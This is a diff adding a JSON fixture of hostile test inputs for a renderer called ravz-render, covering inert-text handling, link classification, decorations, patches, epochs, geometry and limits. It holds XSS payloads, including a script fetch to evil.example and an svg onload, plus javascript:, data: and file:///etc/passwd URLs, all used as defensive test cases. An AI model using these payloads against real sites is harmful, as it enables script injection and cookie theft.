@@ -1,0 +1,182 @@
+{
+  "contractVersion": 1,
+  "area": "render",
+  "description": "Hostile and adversarial input corpus for ravz-render (limits, XSS/script strings, unsafe URLs, adversarial decorations, hostile patches, and stale/overflow geometry).",
+  "cases": [
+    {
+      "id": "hostile-ren-xss-text-inert-001",
+      "category": "inert-text",
+      "input": {
+        "text": "<img src=x onerror=alert(1)><script>fetch('https://evil.example')</script>\u202eRTL_OVERRIDE",
+        "codeLanguage": "\"><script>alert(2)</script>"
+      },
+      "expectedOutcome": "bounded_success",
+      "covers": [
+        "REN-008",
+        "REN-012"
+      ]
+    },
+    {
+      "id": "hostile-ren-unsafe-links-002",
+      "category": "link-classification",
+      "input": {
+        "urls": [
+          "javascript:alert(document.cookie)",
+          "vbscript:msgbox(1)",
+          "data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",
+          "file:///etc/passwd",
+          "//evil.example/protocol-relative",
+          "https://ravz.dev/safe\u0007bell",
+          "custom-app://open/doc/42",
+          "https://ravz.dev/docs#intro",
+          "/relative/path"
+        ]
+      },
+      "expectedClassifications": [
+        "unsafe",
+        "unsafe",
+        "unsafe",
+        "unsafe",
+        "unsafe",
+        "unsafe",
+        "unknown",
+        "safe",
+        "safe"
+      ],
+      "expectedOutcome": "bounded_success",
+      "covers": [
+        "REN-015"
+      ]
+    },
+    {
+      "id": "hostile-ren-unknown-blocks-and-atoms-003",
+      "category": "unknown-content",
+      "input": {
+        "unknownBlockKind": "vendor_evil.<svg onload=alert(1)>",
+        "unknownAtomKind": "vendor.unknown_chip",
+        "unknownMarkKey": "vendor.blink_mark"
+      },
+      "expectedOutcome": "bounded_success_with_diagnostics",
+      "expectedDiagnosticCode": "REN-009",
+      "covers": [
+        "REN-008",
+        "REN-009"
+      ]
+    },
+    {
+      "id": "hostile-ren-decorations-invalid-and-clamped-004",
+      "category": "decorations",
+      "input": {
+        "blockText": "Hello 👨‍👩‍👧‍👦 World",
+        "decorations": [
+          {
+            "id": 1,
+            "blockExists": false,
+            "start": 0,
+            "end": 5,
+            "expect": "dropped"
+          },
+          {
+            "id": 2,
+            "blockExists": true,
+            "start": 8,
+            "end": 3,
+            "expect": "dropped"
+          },
+          {
+            "id": 3,
+            "blockExists": true,
+            "start": 7,
+            "end": 12,
+            "expect": "dropped_mid_utf8"
+          },
+          {
+            "id": 4,
+            "blockExists": true,
+            "start": 0,
+            "end": 9999,
+            "expect": "clamped_to_end"
+          },
+          {
+            "id": 5,
+            "blockExists": true,
+            "start": 9999,
+            "end": 10005,
+            "expect": "dropped_past_eof"
+          }
+        ]
+      },
+      "expectedOutcome": "bounded_success_with_diagnostics",
+      "expectedDiagnosticCode": "REN-011",
+      "covers": [
+        "REN-011"
+      ]
+    },
+    {
+      "id": "hostile-ren-patch-cycle-and-oob-005",
+      "category": "hostile-patches",
+      "input": {
+        "scenarios": [
+          "move_into_own_descendant",
+          "insert_duplicate_block_id",
+          "remove_missing_block_id",
+          "anchor_after_non_sibling",
+          "text_edit_out_of_range",
+          "text_edit_unit_mismatch"
+        ]
+      },
+      "expectedOutcome": "error",
+      "expectedError": "PATCH_INVALID",
+      "covers": [
+        "REN-004",
+        "PATCH_INVALID"
+      ]
+    },
+    {
+      "id": "hostile-ren-epoch-gap-and-duplicate-006",
+      "category": "epoch-protocol",
+      "input": {
+        "scenarios": [
+          "duplicate_epoch",
+          "skipped_epoch",
+          "reordered_epoch"
+        ]
+      },
+      "expectedOutcome": "error",
+      "expectedError": "RESYNC_REQUIRED",
+      "covers": [
+        "REN-014",
+        "RESYNC_REQUIRED"
+      ]
+    },
+    {
+      "id": "hostile-ren-geometry-stale-and-overflow-007",
+      "category": "geometry",
+      "input": {
+        "staleEpoch": 1,
+        "activeEpoch": 2,
+        "overflowX": 2147483640,
+        "overflowWidth": 1024
+      },
+      "expectedOutcome": "error",
+      "expectedError": "STALE_GEOMETRY",
+      "covers": [
+        "REN-018",
+        "STALE_GEOMETRY"
+      ]
+    },
+    {
+      "id": "hostile-ren-limit-nodes-008",
+      "category": "limits",
+      "input": {
+        "maxNodes": 3,
+        "actualBlocks": 5
+      },
+      "expectedOutcome": "error",
+      "expectedError": "REN-019",
+      "covers": [
+        "REN-019"
+      ]
+    }
+  ]
+}
